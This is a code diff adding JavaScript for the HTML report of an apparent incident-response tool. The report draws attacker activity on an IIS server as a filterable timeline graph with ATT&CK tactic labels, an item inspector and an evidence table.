+nodes.forEach(function (n) { if (n.parent && byId[n.parent]) { (children[n.parent] = children[n.parent] || []).push(n.id); } });
+
+// ---------- small helpers: text only, never HTML ----------
+function el(tag, cls, text) { var e = document.createElement(tag); if (cls) e.className = cls; if (text !== undefined && text !== null) e.textContent = String(text); return e; }
+function sv(tag, attrs, text) { var e = document.createElementNS(SVG, tag); if (attrs) for (var k in attrs) e.setAttribute(k, attrs[k]); if (text !== undefined) e.textContent = String(text); return e; }
+function $(id) { return document.getElementById(id); }
+function store(k, v) { try { if (v === undefined) return window.localStorage.getItem(k); window.localStorage.setItem(k, v); } catch (e) { return null; } }
+function plural(n, one, many) { return n + ' ' + (n === 1 ? one : many); }
+function cut(s, n) { s = String(s || ''); return s.length > n ? s.slice(0, Math.max(1, n - 1)) + '\u2026' : s; }
+function gapText(ms) {
+  var s = Math.round(ms / 1000); if (s < 60) return '';
+  var m = Math.floor(s / 60), h = Math.floor(m / 60), d = Math.floor(h / 24);
+  if (d) return '+' + d + ' d' + (h % 24 ? ' ' + (h % 24) + ' h' : '');
+  if (h) return '+' + h + ' h' + (m % 60 ? ' ' + (m % 60) + ' min' : '');
+  return '+' + m + ' min';
+}
+function copyText(t) {
+  function fallback() { var a = el('textarea'); a.value = t; document.body.appendChild(a); a.select(); try { document.execCommand('copy'); } catch (e) {} a.remove(); }
+  try { if (navigator.clipboard && window.isSecureContext) navigator.clipboard.writeText(t).catch(fallback); else fallback(); } catch (e) { fallback(); }
+}
+
+// ---------- state ----------
+var allTactics = [], allTechs = {}, allIps = [], laneTotal = {};
+nodes.forEach(function (n) {
+  laneTotal[n.lane] = (laneTotal[n.lane] || 0) + 1;
+  n.mitre.forEach(function (m) { (m.tactics || []).forEach(function (t) { if (allTactics.indexOf(t) < 0) allTactics.push(t); (allTechs[t] = allTechs[t] || {})[m.id] = m.name; }); });
+  n.ips.forEach(function (ip) { if (allIps.indexOf(ip) < 0) allIps.push(ip); });
+});
+allTactics.sort(function (a, b) { var x = TACTIC_ORDER.indexOf(a), y = TACTIC_ORDER.indexOf(b); return (x < 0 ? 99 : x) - (y < 0 ? 99 : y); });
+var ipResult = {}; nodes.forEach(function (n) { if (n.lane === 'ip') ipResult[n.ips[0]] = n.result; });
+
+var S = { lanes: {}, ops: {}, tactics: {}, techs: {}, noTech: true, str: { 1: true, 2: true, 3: true }, ips: {}, noIp: true, onlyLed: false,
+  preset: 'all', view: 'analyst', zoom: 1, tab: 'graph', sel: null, hover: null };
+function setAll(v) {
+  LANES.forEach(function (l) { S.lanes[l.key] = v; }); FILE_OPS.forEach(function (o) { S.ops[o[0]] = v; });
+  allTactics.forEach(function (t) { S.tactics[t] = v; Object.keys(allTechs[t]).forEach(function (id) { S.techs[id] = v; }); });
+  allIps.forEach(function (ip) { S.ips[ip] = v; }); S.noTech = v; S.noIp = v; S.str = { 1: v, 2: v, 3: v }; S.onlyLed = false;
+}
+function preset(name) {
+  setAll(true); S.preset = name;
+  if (name === 'core') { S.lanes.refused = false; S.ops.changed = false; S.ops.deleted = false; S.onlyLed = true; }
+  if (name === 'webfiles') { S.lanes.cmd = false; S.lanes.alert = false; S.lanes.refused = false; }
+}
+function isVisible(n) {
+  if (!S.lanes[n.lane]) return false;
+  if (n.lane === 'file' && n.fileOp && S.ops[n.fileOp] === false) return false;
+  if (!S.str[n.strength]) return false;
+  if (n.ips.length ? !n.ips.some(function (ip) { return S.ips[ip]; }) : !S.noIp) return false;
+  if (n.mitre.length) { if (!n.mitre.some(function (m) { return S.techs[m.id] && (m.tactics || []).some(function (t) { return S.tactics[t]; }); })) return false; }
+  else if (!S.noTech) return false;
+  if (S.onlyLed && n.lane === 'compiled' && !(children[n.id] || []).length) return false;
+  return true;
+}
+
+// ---------- header, summary, notice ----------
+function buildHeader() {
+  $('hostName').textContent = meta.host ? '\u2014 ' + meta.host : '';
+  $('runLine').textContent = (meta.tool || 'NemesIIS Hunter') + ' v' + (meta.version || '') + ' \u00B7 ' + (meta.cve || '') + ' \u00B7 generated ' + (meta.runUtc || '') + ' UTC';
+  $('caveat').textContent = sum.caveat || '';
+  if (meta.capped) { var nb = $('notice'); nb.hidden = false; nb.textContent = 'This page shows ' + meta.shown + ' of ' + meta.total + ' items, to stay fast. File changes and deletions were left out first. All items are in Timeline.csv.'; }
+  var cards = $('cards'); cards.textContent = '';
+  var lv = sum.worstResultLevel || 'good';
+  var c = el('div', 'card status lv-' + lv); c.appendChild(el('div', 'k', 'How far the attacker got'));
+  var v = el('div', 'v'); v.appendChild(el('span', 'icon', LEVEL_ICON[lv] || '')); v.appendChild(document.createTextNode(sum.worstResult || '-')); c.appendChild(v); cards.appendChild(c);
+  function card(k, val, small, wide) { var x = el('div', 'card' + (wide ? ' wide' : '')); x.appendChild(el('div', 'k', k)); x.appendChild(el('div', 'v' + (small ? ' small' : ''), val)); cards.appendChild(x); }
+  card('Attacker IPs', (sum.attackerCount || 0) + (sum.ranCommandsCount ? ' (' + sum.ranCommandsCount + ' ran commands)' : ''), !!sum.ranCommandsCount);
+  card('First / last activity (UTC)', sum.firstUtc ? sum.firstUtc + ' \u2192 ' + (String(sum.lastUtc).slice(0, 10) === String(sum.firstUtc).slice(0, 10) ? String(sum.lastUtc).slice(11) : sum.lastUtc) + ' (' + sum.durationText + ')' : '-', true);
+  card('Commands and programs', sum.commands || 0);
+  card('Files created / deleted', (sum.filesCreated || 0) + ' / ' + (sum.filesDeleted || 0));
+  card('Confirmed ATT&CK techniques', (sum.confirmedTechniques || []).length ? sum.confirmedTechniques.join(', ') : 'None', true, true);
+  var ol = $('storyList'); ol.textContent = '';
+  (sum.story || []).forEach(function (s) { ol.appendChild(el('li', null, s)); });
+  if (!(sum.story || []).length) ol.appendChild(el('li', null, 'No attack steps were found.'));
+}
+
+// ---------- filter panel ----------
+function filterLine(cls, text, checked, onChange, count, swatch, extra) {
+  var lab = el('label', cls); var cb = el('input'); cb.type = 'checkbox'; cb.checked = !!checked;
+  cb.addEventListener('change', function () { onChange(cb.checked); S.preset = 'custom'; render(); });
+  lab.appendChild(cb);
+  if (swatch) { var sw = el('span', 'sw'); sw.style.background = 'var(--l-' + swatch + ')'; lab.appendChild(sw); }
+  lab.appendChild(el('span', null, text)); if (extra) lab.appendChild(extra);
+  var c = el('span', 'cnt', count); lab.appendChild(c); return lab;
+}
+function buildFilters(vis) {
+  var f = $('filters'); f.textContent = '';
+  function count(pred) { var a = 0, b = 0; nodes.forEach(function (n) { if (pred(n)) { b++; if (vis[n.id]) a++; } }); return a + '/' + b; }
+  f.appendChild(el('h3', null, 'Layers'));
+  LANES.forEach(function (l) {
+    var line = filterLine(null, l.label, S.lanes[l.key], function (v) { S.lanes[l.key] = v; }, count(function (n) { return n.lane === l.key; }), l.key);
+    if (!laneTotal[l.key]) line.classList.add('off'); f.appendChild(line);
+    if (l.key === 'compiled') f.appendChild(filterLine('sub', 'Only pages that led to something', S.onlyLed, function (v) { S.onlyLed = v; }, ''));
+    if (l.key === 'file') FILE_OPS.forEach(function (o) { f.appendChild(filterLine('sub', o[2] + '  ' + o[1], S.ops[o[0]], function (v) { S.ops[o[0]] = v; }, count(function (n) { return n.fileOp === o[0]; }))); });
+  });
+  var at = el('div', 'analyst-only'); f.appendChild(at);
+  at.appendChild(el('h3', null, 'ATT&CK tactics and techniques'));
+  allTactics.forEach(function (t) {
+    at.appendChild(filterLine(null, t, S.tactics[t], function (v) { S.tactics[t] = v; }, count(function (n) { return n.mitreTactics.indexOf(t) >= 0; })));
+    Object.keys(allTechs[t]).sort().forEach(function (id) {
+      var line = filterLine('sub2', id, S.techs[id], function (v) { S.techs[id] = v; }, count(function (n) { return n.mitreIds.indexOf(id) >= 0; }));
+      line.title = allTechs[t][id]; at.appendChild(line);
+    });
+  });
+  at.appendChild(filterLine(null, 'No technique', S.noTech, function (v) { S.noTech = v; }, count(function (n) { return !n.mitre.length; })));
+  at.appendChild(el('h3', null, 'How sure the link is'));
+  [3, 2, 1].forEach(function (s) { at.appendChild(filterLine(null, STRENGTH_LONG[s], S.str[s], function (v) { S.str[s] = v; }, count(function (n) { return n.strength === s; }))); });
+  f.appendChild(el('h3', null, 'Attacker IP'));
+  allIps.forEach(function (ip) {
+    var chip = null; if (ipResult[ip]) { chip = el('span', 'chip lv-' + levelOf(ipResult[ip]), ipResult[ip]); }
+    var line = filterLine(null, ip, S.ips[ip], function (v) { S.ips[ip] = v; }, count(function (n) { return n.ips.indexOf(ip) >= 0; }), null, chip);
+    line.querySelector('span').classList.add('mono');
+    var row = el('div', 'iprow'); row.appendChild(line);
+    var only = el('button', 'only', 'Only this IP'); only.type = 'button'; only.title = 'Show only this IP';
+    only.addEventListener('click', function () { allIps.forEach(function (x) { S.ips[x] = (x === ip); }); S.noIp = false; S.preset = 'custom'; render(); });
+    row.appendChild(only); f.appendChild(row);
+  });
+  f.appendChild(filterLine(null, 'No IP named', S.noIp, function (v) { S.noIp = v; }, count(function (n) { return !n.ips.length; })));
+  var rb = el('button', 'reset', 'Reset filters'); rb.type = 'button'; rb.addEventListener('click', function () { preset(S.view === 'manager' ? 'core' : 'all'); render(); }); f.appendChild(rb);
+}
+function levelOf(r) { if (!r) return 'good'; if (/^Tried/.test(r)) return 'warning'; if (/\bmay\b/i.test(r)) return 'serious'; return 'critical'; }
+
+// ---------- layout ----------
+function layout(visNodes) {
+  var pos = {}, groups = [], x = LABEL_W + 20 + (visNodes.some(function (n) { return n.lane === 'ip'; }) ? 96 : 0), slotW = SLOT * S.zoom, prev = null, g = null, slotEpoch = null, slotLanes = {};
+  visNodes.forEach(function (n) {
+    var key = n.step ? 's' + n.step : 'free';
+    if (!g || key !== g.key) {
+      if (g) { g.x1 = x; x += GAP; }
+      g = { key: key, step: n.step, x0: x, first: n, last: n, gap: prev ? gapText(n.utcEpochMs - prev.utcEpochMs) : '' }; groups.push(g);
+      x += slotW / 2; slotEpoch = n.utcEpochMs; slotLanes = {};
+    } else if (slotLanes[n.lane] || n.utcEpochMs !== slotEpoch) { x += slotW; slotEpoch = n.utcEpochMs; slotLanes = {}; }
+    slotLanes[n.lane] = true; pos[n.id] = x; g.last = n; prev = n;
+  });
+  if (g) { x += slotW / 2; g.x1 = x; }
+  return { pos: pos, groups: groups, width: Math.max(x + 40, 400) };
+}
+var IP_ROW = 26, IP_ROWS_MAX = 8;
+function lanePlan(vis, list) {
+  var y = 0, out = { ipRow: {} }, k = 0;
+  list.forEach(function (n) { if (n.lane === 'ip' && out.ipRow[n.id] === undefined) out.ipRow[n.id] = (k++) % IP_ROWS_MAX; });      // shortcut: past 8 IPs the rows repeat, rails can overlap
+  LANES.forEach(function (l) {
+    var has = laneTotal[l.key] && S.lanes[l.key]; var h = has ? (l.key === 'ip' ? Math.max(LANE_H, 30 + Math.min(k, IP_ROWS_MAX) * IP_ROW) : LANE_H) : LANE_MIN;
+    out[l.key] = { y0: y, h: h, cy: y + (has ? (l.key === 'ip' ? 20 : 26) : h / 2), open: has, empty: !laneTotal[l.key] }; y += h;
+  });
+  out.height = y; return out;
+}
+
+// ---------- shapes ----------
+function shape(n) {
+  var g = sv('g'), s;
+  switch (n.lane) {
+    case 'ip': g.appendChild(sv('circle', { r: 11, class: 'ring' })); s = sv('circle', { r: 7 }); break;
+    case 'web': s = sv('rect', { x: -9, y: -7, width: 18, height: 14, rx: 4 }); break;
+    case 'refused': s = sv('rect', { x: -8, y: -8, width: 16, height: 16 }); break;
+    case 'compiled': s = sv('path', { d: 'M-7,-9 H3 L7,-5 V9 H-7 Z' }); break;
+    case 'cmd': s = sv('path', { d: 'M9,0 L4.5,7.8 H-4.5 L-9,0 L-4.5,-7.8 H4.5 Z' }); break;
+    case 'file': s = sv('rect', { x: -7.5, y: -7.5, width: 15, height: 15, rx: 2 }); break;
+    default: s = sv('path', { d: 'M0,-9 L9,7 H-9 Z' });
+  }
+  s.setAttribute('class', 'shape'); g.appendChild(s);
+  if (n.lane === 'refused') g.appendChild(sv('path', { d: 'M-6,6 L6,-6', stroke: '#ffffff', 'stroke-width': 2 }));
+  if (n.lane === 'compiled') g.appendChild(sv('path', { d: 'M3,-9 V-5 H7', fill: 'none', stroke: 'var(--surface)', 'stroke-width': 1.2 }));
+  if (n.lane === 'file') { var op = FILE_OPS.filter(function (o) { return o[0] === n.fileOp; })[0]; if (op) g.appendChild(sv('text', { class: 'glyph', 'text-anchor': 'middle', y: 3.5 }, op[2])); }
+  return g;
+}
+
+// ---------- render ----------
+var current = { vis: {}, pos: {}, lanes: null, list: [] };
+function render() {
+  var vis = {}, list = [];
+  nodes.forEach(function (n) { if (isVisible(n)) { vis[n.id] = true; list.push(n); } });
+  list.sort(function (a, b) { return a.order - b.order; });
+  if (S.sel && !vis[S.sel]) { S.sel = null; closeInspector(); }
+  var L = layout(list), lanes = lanePlan(vis, list);
+  function yOf(n) { return y0 + lanes[n.lane].cy + (n.lane === 'ip' ? (lanes.ipRow[n.id] || 0) * IP_ROW : 0); }
+  var tactics = allTactics.filter(function (t) { return list.some(function (n) { return n.mitreTactics.indexOf(t) >= 0; }); });
+  var ribH = tactics.length ? tactics.length * 11 + 8 : 0, y0 = TOP + ribH + 4, H = y0 + lanes.height + AXIS_H;
+  current = { vis: vis, pos: L.pos, lanes: lanes, list: list, y0: y0, width: L.width };
+  var svg = $('graph'); svg.textContent = ''; svg.setAttribute('width', L.width); svg.setAttribute('height', H); svg.setAttribute('viewBox', '0 0 ' + L.width + ' ' + H);
+  var defs = sv('defs');
+  [['arr-n', 'var(--edge)'], ['arr-b', 'var(--bridge)']].forEach(function (m) {
+    var mk = sv('marker', { id: m[0], viewBox: '0 0 10 10', refX: 9, refY: 5, markerWidth: 6, markerHeight: 6, orient: 'auto-start-reverse' });
+    mk.appendChild(sv('path', { d: 'M0,0 L10,5 L0,10 z', style: 'fill:' + m[1] })); defs.appendChild(mk);
+  });
+  svg.appendChild(defs);
+  var gBg = sv('g'), gRib = sv('g'), gEdge = sv('g'), gNode = sv('g'), gLab = sv('g');
+  svg.appendChild(gBg); svg.appendChild(gRib); svg.appendChild(gEdge); svg.appendChild(gNode); svg.appendChild(gLab);
+  // step groups: alternating background, tag, gap label, axis tick
+  var lastDate = '', lastLabelEnd = -1;
+  L.groups.forEach(function (g, i) {
+    if (i % 2 === 0) gBg.appendChild(sv('rect', { class: 'grp-bg', x: g.x0, y: 0, width: g.x1 - g.x0, height: y0 + lanes.height }));
+    if (g.step) gBg.appendChild(sv('text', { class: 'step-tag', x: g.x0 + 4, y: 15 }, 'Step ' + g.step));
+    if (g.gap) gBg.appendChild(sv('text', { class: 'gap-text', x: g.x0 - GAP / 2, y: y0 + lanes.height + 32, 'text-anchor': 'middle' }, g.gap));
+    var t = String(g.first.utc || ''), d = t.slice(0, 10);
+    gBg.appendChild(sv('line', { class: 'axis-line', x1: g.x0, x2: g.x0, y1: y0 + lanes.height, y2: y0 + lanes.height + 6 }));
+    var axisText = (d !== lastDate ? d + ' ' : '') + t.slice(11);
+    if (g.x0 + 3 > lastLabelEnd) { gBg.appendChild(sv('text', { class: 'axis-text', x: g.x0 + 3, y: y0 + lanes.height + 18 }, axisText)); lastLabelEnd = g.x0 + 3 + axisText.length * 6.2 + 6; lastDate = d; }
+  });
+  gBg.appendChild(sv('line', { class: 'axis-line', x1: LABEL_W, x2: L.width, y1: y0 + lanes.height, y2: y0 + lanes.height }));
+  LANES.forEach(function (l) { var ln = lanes[l.key]; gBg.appendChild(sv('line', { class: 'lane-sep', x1: 0, x2: L.width, y1: y0 + ln.y0 + ln.h, y2: y0 + ln.y0 + ln.h })); });
+  // ATT&CK ribbon: one row per tactic, a bar where visible items have it; a tactic that comes back gets a new bar
+  var slotW = SLOT * S.zoom, rank = { Confirmed: 3, Likely: 2 };
+  tactics.forEach(function (t, ti) {
+    var y = TOP + ti * 11, run = null;
+    function flush() { if (!run) return; var cls = run.lv >= 3 ? 'rib-strong' : run.lv === 2 ? 'rib-mid' : 'rib-hint';
+      var r = sv('rect', { class: cls, x: run.a - slotW * 0.4, y: y, width: run.b - run.a + slotW * 0.8, height: 8, rx: 2 }); r.appendChild(sv('title', null, t)); gRib.appendChild(r); run = null; }
+    list.forEach(function (n) {
+      var lv = 0; n.mitre.forEach(function (m) { if ((m.tactics || []).indexOf(t) >= 0) lv = Math.max(lv, rank[m.level] || 1); });
+      if (!lv) return; var x = L.pos[n.id];
+      if (run && x - run.b <= slotW * 1.5 + GAP) { run.b = x; run.lv = Math.max(run.lv, lv); } else { flush(); run = { a: x, b: x, lv: lv }; }
+    });
+    flush();
+  });
+  // edges, with bridges over hidden items
+  var drawn = [];
+  list.forEach(function (n) {
+    if (!n.parent) return;
+    var s = n.strength, hidden = [], p = byId[n.parent];
+    while (p && !vis[p.id]) { hidden.push(p); s = Math.min(s, p.strength || 3); p = byId[p.parent]; }
+    if (!p) return;
+    drawn.push({ from: p, to: n, s: hidden.length ? s : n.strength, hidden: hidden });
+  });
+  var rails = {};
+  drawn.forEach(function (e) { if (e.from.lane === 'ip') rails[e.from.id] = Math.max(rails[e.from.id] || 0, L.pos[e.to.id]); });
+  Object.keys(rails).forEach(function (id) {
+    var ry = yOf(byId[id]), rail = sv('path', { class: 'edge rail', d: 'M' + (L.pos[id] + 12) + ',' + ry + ' H' + rails[id] });
+    rail.dataset.a = id; rail.dataset.b = id; rail.appendChild(sv('title', null, 'Requests sent by this IP')); gEdge.appendChild(rail);
+  });
+  drawn.forEach(function (e) {
+    var x1 = L.pos[e.from.id], y1 = yOf(e.from), x2 = L.pos[e.to.id], y2 = yOf(e.to), d;
+    if (e.from.lane === 'ip') { x1 = x2; }
+    var back = x2 < x1 - 1;      // a command linked to a later request that read its output: draw it forward in time
+    if (back) { var tx = x1, ty = y1; x1 = x2; y1 = y2; x2 = tx; y2 = ty; }
+    if (Math.abs(x2 - x1) < 1) { var dir = y2 > y1 ? 1 : -1; d = 'M' + x1 + ',' + (y1 + 10 * dir) + ' L' + x2 + ',' + (y2 - 12 * dir); }
+    else { var dx = Math.max(18, (x2 - x1) / 2); d = 'M' + (x1 + 10) + ',' + y1 + ' C' + (x1 + dx) + ',' + y1 + ' ' + (x2 - dx) + ',' + y2 + ' ' + (x2 - 12) + ',' + y2; }
+    var cls = 'edge s' + e.s + (e.hidden.length ? ' bridge' : '');
+    var path = sv('path', { class: cls, d: d, 'marker-end': 'url(#' + (e.hidden.length ? 'arr-b' : 'arr-n') + ')' });
+    path.dataset.a = e.from.id; path.dataset.b = e.to.id;
+    var tipText = e.hidden.length
+      ? 'Bridged over ' + plural(e.hidden.length, 'hidden item', 'hidden items') + ' (' + e.hidden.map(function (h) { return LANE_NAME[h.lane]; }).join(', ') + '). Weakest link: ' + STRENGTH[e.s].toLowerCase() + '.'
+      : back ? 'The output file of this command was read by this later request (' + (WHY[e.to.why] || e.to.why) + ') \u2014 ' + STRENGTH[e.s].toLowerCase() + '.'
+      : 'Linked by ' + (WHY[e.to.why] || e.to.why || 'the script') + ' \u2014 ' + STRENGTH[e.s].toLowerCase() + '.';
+    path.appendChild(sv('title', null, tipText)); gEdge.appendChild(path);
+    if (e.hidden.length) {
+      var mx = (x1 + x2) / 2, my = (y1 + y2) / 2, chip = sv('g', { class: 'bridge-chip', transform: 'translate(' + mx + ',' + my + ')' });
+      chip.dataset.a = e.from.id; chip.dataset.b = e.to.id;
+      chip.appendChild(sv('rect', { x: -8, y: -6, width: 16, height: 12, rx: 6 })); chip.appendChild(sv('text', { 'text-anchor': 'middle', y: 3 }, '\u22EF'));
+      chip.appendChild(sv('title', null, tipText)); gEdge.appendChild(chip);
+    }
+  });
+  current.drawn = drawn;
+  // nodes and labels; a label gets the room up to the next item in its lane
+  // labels take two rows in turn, so each one has room up to the item after next in its lane
+  var nextX = {}, laneSeen = {}, row = {};
+  list.forEach(function (n) {
+    var seen = laneSeen[n.lane] = laneSeen[n.lane] || []; row[n.id] = seen.length % 2;
+    if (seen.length >= 2) nextX[seen[seen.length - 2].id] = L.pos[n.id];
+    seen.push(n);
+  });
+  list.forEach(function (n) {
+    var x = L.pos[n.id], y = yOf(n);
+    var g = sv('g', { class: 'node n-' + n.lane + (S.sel === n.id ? ' sel' : ''), transform: 'translate(' + x + ',' + y + ')', tabindex: -1 });
+    g.dataset.id = n.id;
+    g.appendChild(sv('circle', { class: 'halo', r: 14 }));
+    if (n.strength === 1) g.appendChild(sv('circle', { class: 'weak', r: 12.5 }));
+    g.appendChild(shape(n));
+    var room = (nextX[n.id] !== undefined ? nextX[n.id] - x : 220) - 6, fs = S.view === 'manager' ? 7.2 : 6.2, chars = Math.floor(room / fs);
+    if (chars >= 4 || n.lane === 'ip') {
+      var ly = row[n.id] ? 39 : 24, lt = n.lane === 'ip' ? sv('text', { class: 'label mono', x: -15, y: 4, 'text-anchor': 'end' }, n.label) : sv('text', { class: 'label', x: -9, y: ly }, cut(n.label, chars)); if (S.view === 'manager') lt.style.fontSize = '13px'; g.appendChild(lt);
+      if (S.view !== 'manager' && S.zoom >= 1.2 && n.mitreIds.length) g.appendChild(sv('text', { class: 'chips', x: -9, y: ly + 11 }, cut(n.mitreIds.join(' '), chars + 4)));
+    }
+    gNode.appendChild(g);
+  });
+  // lane and ribbon labels: drawn in the graph (for print) and in a fixed copy on the left (for scrolling)
+  function labelsInto(target, width) {
+    target.appendChild(sv('rect', { class: 'bg', x: 0, y: 0, width: width, height: H }));
+    target.appendChild(sv('line', { class: 'lane-sep', x1: width - 0.5, x2: width - 0.5, y1: 0, y2: H }));
+    tactics.forEach(function (t, ti) {
+      var tx = sv('text', { class: 'rib-label clickable', x: 12, y: TOP + ti * 11 + 8 }, t); tx.appendChild(sv('title', null, 'Click to hide or show ' + t));
+      tx.addEventListener('click', function () { S.tactics[t] = !S.tactics[t]; S.preset = 'custom'; render(); }); target.appendChild(tx);
+    });
+    LANES.forEach(function (l) {
+      var ln = lanes[l.key], g = sv('g', { transform: 'translate(0,' + (y0 + ln.cy) + ')' });
+      if (ln.open) { var s = shape({ lane: l.key, fileOp: null }); s.setAttribute('transform', 'translate(20,0) scale(.8)'); s.setAttribute('class', 'node n-' + l.key); g.appendChild(s); }
+      g.appendChild(sv('text', { class: ln.open ? 'lane-label' : 'lane-empty', x: 36, y: 4 }, l.label + (ln.empty ? ' (none)' : !S.lanes[l.key] ? ' (hidden)' : '')));
+      target.appendChild(g);
+    });
+    target.appendChild(sv('text', { class: 'axis-text', x: 12, y: y0 + lanes.height + 18 }, 'Time (UTC)'));
+  }
+  labelsInto(gLab, LABEL_W);
+  var lab = $('labels'); lab.textContent = ''; lab.setAttribute('width', LABEL_W); lab.setAttribute('height', H); labelsInto(lab, LABEL_W);
+  syncLabels();
+  $('empty').hidden = list.length > 0;
+  if (!nodes.length) $('empty').textContent = 'No injected .compiled files were found, so there is nothing to draw. Read Summary.txt for the warnings.';
+  else $('empty').textContent = 'All items are hidden by the filters. Use "Show all" or "Reset filters".';
+  buildFilters(vis); buildTable(list); markButtons(); applyHover();
+  $('printLine').textContent = (meta.tool || '') + ' v' + (meta.version || '') + ' \u2014 ' + (meta.cve || '') + ' \u2014 generated ' + (meta.runUtc || '') + ' UTC \u2014 filters: ' +
+    ({ all: 'Show all', core: 'Core attack chain', webfiles: 'Web + file changes' }[S.preset] || 'custom') + ' \u2014 ' + list.length + ' of ' + nodes.length + ' items shown';
+}
+function syncLabels() { var sc = $('graphScroll'); $('labels').style.transform = 'translateY(' + (-sc.scrollTop) + 'px)'; }
+
+// ---------- hover / highlight ----------
+function chainOf(id) {
+  var set = {}, up = {}, down = {};
+  (current.drawn || []).forEach(function (e) { (down[e.from.id] = down[e.from.id] || []).push(e.to.id); up[e.to.id] = e.from.id; });
+  set[id] = true; var p = up[id]; while (p && !set[p]) { set[p] = true; p = up[p]; }
+  var stack = [id]; while (stack.length) { var c = stack.pop(); (down[c] || []).forEach(function (k) { if (!set[k]) { set[k] = true; stack.push(k); } }); }
+  return set;
+}
+function applyHover() {
+  var svg = $('graph'), focus = S.hover || S.sel;
+  if (!focus || !current.vis[focus]) { svg.classList.remove('dim'); return; }
+  var set = chainOf(focus); svg.classList.add('dim');
+  svg.querySelectorAll('.node').forEach(function (g) { g.classList.toggle('hl', !!set[g.dataset.id]); });
+  svg.querySelectorAll('.edge, .bridge-chip').forEach(function (p) { p.classList.toggle('hl', !!(set[p.dataset.a] && set[p.dataset.b])); });
+}
+function showTip(n, ev) {
+  var t = $('tip'); t.textContent = '';
+  t.appendChild(el('div', null, n.label));
+  t.appendChild(el('div', 't', LANE_NAME[n.lane] + ' \u00B7 ' + (n.utc || '') + ' UTC' + (n.step ? ' \u00B7 Step ' + n.step : '')));
+  t.appendChild(el('div', 't', 'How sure: ' + STRENGTH[n.strength] + (n.why ? ' (' + (WHY[n.why] || n.why) + ')' : '')));
+  if (n.mitreIds.length) t.appendChild(el('div', 't', n.mitreIds.join(', ')));
+  t.hidden = false; moveTip(ev);
+}
+function moveTip(ev) { var t = $('tip'); var x = Math.min(ev.clientX + 14, window.innerWidth - t.offsetWidth - 8), y = Math.min(ev.clientY + 14, window.innerHeight - t.offsetHeight - 8); t.style.left = x + 'px'; t.style.top = y + 'px'; }
+
+// ---------- inspector ----------
+function closeInspector() { $('inspector').hidden = true; $('main').classList.remove('inspecting'); }
+function select(id, scroll) {
+  S.sel = id; var n = byId[id]; if (!n) return;
+  var box = $('inspector'); box.textContent = ''; box.hidden = false; $('main').classList.add('inspecting');
+  var head = el('div', 'head'); var chip = el('span', 'lanechip');
+  var mini = sv('svg', { width: 20, height: 20, viewBox: '-11 -11 22 22' }); var s = shape(n); s.setAttribute('class', 'node n-' + n.lane); mini.appendChild(s); chip.appendChild(mini);
+  chip.appendChild(document.createTextNode(LANE_NAME[n.lane])); head.appendChild(chip);
+  var x = el('button', 'close', 'Close \u2715'); x.type = 'button'; x.addEventListener('click', function () { S.sel = null; closeInspector(); render(); }); head.appendChild(x); box.appendChild(head);
+  box.appendChild(el('div', 'sub', (n.utc || '') + ' UTC' + (n.step ? ' \u00B7 Step ' + n.step + ' in Timeline.csv' : '')));
+  box.appendChild(el('h2', null, n.label));
+  function section(title, rows, analystOnly) {
+    rows = rows.filter(function (r) { return r[1] !== '' && r[1] !== null && r[1] !== undefined && !(Array.isArray(r[1]) && !r[1].length); });
+    if (!rows.length) return;
+    var wrap = el('div', analystOnly ? 'analyst-only' : null); wrap.appendChild(el('h4', null, title)); var dl = el('dl');
+    rows.forEach(function (r) {
+      dl.appendChild(el('dt', null, r[0])); var dd = el('dd', r[2] ? 'mono' : null);
+      if (r[1] instanceof Node) dd.appendChild(r[1]); else dd.textContent = String(r[1]);
+      if (r[2]) { var cb = el('button', 'copy', 'Copy'); cb.type = 'button'; var val = String(r[1]); cb.addEventListener('click', function () { copyText(val); cb.textContent = 'Copied'; }); dd.appendChild(cb); }
+      dl.appendChild(dd);
+    });
+    wrap.appendChild(dl); box.appendChild(wrap);
+  }
+  function link(id2) { var a = el('a', null, byId[id2] ? LANE_NAME[byId[id2].lane] + ': ' + byId[id2].label : id2); a.tabIndex = 0; a.addEventListener('click', function () { select(id2, true); render(); }); return a; }
+  var what = el('div'); what.appendChild(el('div', 'box mono', n.detail || n.label));
+  section('What', [['Item', n.kind ? n.kind.toLowerCase() : ''], ['Detail', what], ['File change', n.fileOp || '']]);
+  section('Who', [['IP', n.ips.join(', ')], ['Why this IP', n.ipBasis], ['Result', n.result]]);
+  var mit = n.mitre.map(function (m) { return m.id + ' ' + m.name + ' \u2014 ' + m.level + ' \u2014 ' + (m.tactics || []).join(', '); }).join('\n');
+  section('How sure', [['Link', STRENGTH_LONG[n.strength] + (n.why ? ', by ' + (WHY[n.why] || n.why) : '')], ['Match', n.match], ['ATT&CK', mit]]);
+  var kids = (children[n.id] || []).map(function (k) { return k; });
+  var kidBox = null; if (kids.length) { kidBox = el('div'); kids.forEach(function (k) { kidBox.appendChild(link(k)); kidBox.appendChild(el('br')); }); }
+  section('Link', [['Comes from', n.parent ? link(n.parent) : ''], ['Leads to', kidBox], ['Linked by (CSV)', n.linkedBy]], true);
+  section('File / program', [['Program', n.process, true], ['User', n.user], ['SHA1', n.sha1, true], ['SHA1 from', n.sha1Source]], true);
+  section('Web request', [['Method', n.method], ['Status', n.status], ['URI', n.uri, true], ['User agent', n.userAgent], ['Request ID', n.requestId, true], ['.compiled file', n.compiledFile, true], ['Compiled at', n.compiledUtc ? n.compiledUtc + ' UTC' : '']], true);
+  var raw = el('div', 'box mono', n.raw || '');
+  section('Evidence', [['Where', n.evidence, true], ['Raw', n.raw ? raw : '']], true);
+  if (scroll) scrollToNode(id);
+}
+function scrollToNode(id) {
+  var x = current.pos[id]; if (x === undefined) return; var sc = $('graphScroll');
+  sc.scrollLeft = Math.max(0, x - sc.clientWidth / 2);
+}
+
+// ---------- evidence table ----------
+function buildTable(list) {
+  var wrap = $('tableView'); wrap.textContent = ''; var t = el('table'), th = el('thead'), tr = el('tr');
+  ['Step', 'Time (UTC)', 'Layer', 'What', 'IP', 'How sure', 'ATT&CK'].forEach(function (h) { tr.appendChild(el('th', null, h)); }); th.appendChild(tr); t.appendChild(th);
+  var tb = el('tbody');
+  list.forEach(function (n) {
+    var r = el('tr'); r.tabIndex = 0;
+    r.appendChild(el('td', null, n.step || '')); r.appendChild(el('td', null, n.utc || ''));
+    var lc = el('td'); var sw = el('span', 'sw'); sw.style.background = 'var(--l-' + n.lane + ')'; lc.appendChild(sw); lc.appendChild(document.createTextNode(LANE_NAME[n.lane] + (n.fileOp ? ' (' + n.fileOp + ')' : ''))); r.appendChild(lc);
+    r.appendChild(el('td', 'mono', cut(n.detail || n.label, 160))); r.appendChild(el('td', 'mono', n.ips.join(', ')));
